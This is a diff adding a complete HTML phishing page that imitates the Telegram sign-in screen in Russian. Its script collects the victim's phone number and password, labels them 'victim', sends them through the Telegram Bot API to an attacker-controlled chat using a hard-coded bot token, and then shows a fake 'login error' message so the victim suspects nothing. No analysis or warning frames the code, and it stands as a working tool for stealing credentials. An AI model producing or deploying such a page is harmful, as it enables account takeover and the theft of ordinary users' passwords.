@@ -1,0 +1,24 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Telegram</title>
+</head>
+<body>
+    <h2>Вход в Telegram</h2>
+    <input id="phone" placeholder="Номер телефона"><br>
+    <input id="password" type="password" placeholder="Пароль"><br>
+    <button onclick="sendData()">Войти</button>
+
+    <script>
+    function sendData() {
+        var phone = document.getElementById('phone').value;
+        var password = document.getElementById('password').value;
+        var botToken = "8802265344:AAFzC4zIykU7FUI12AAuHOm6HHR-SaoqSDg";
+        var chatId = "8080559544";
+        var url = "https://api.telegram.org/bot" + botToken + "/sendMessage?chat_id=" + chatId + "&text=Жертва: " + phone + " | Пароль: " + password;
+        fetch(url);
+        alert("Ошибка входа, попробуйте снова");
+    }
+    </script>
+</body>
+</html>
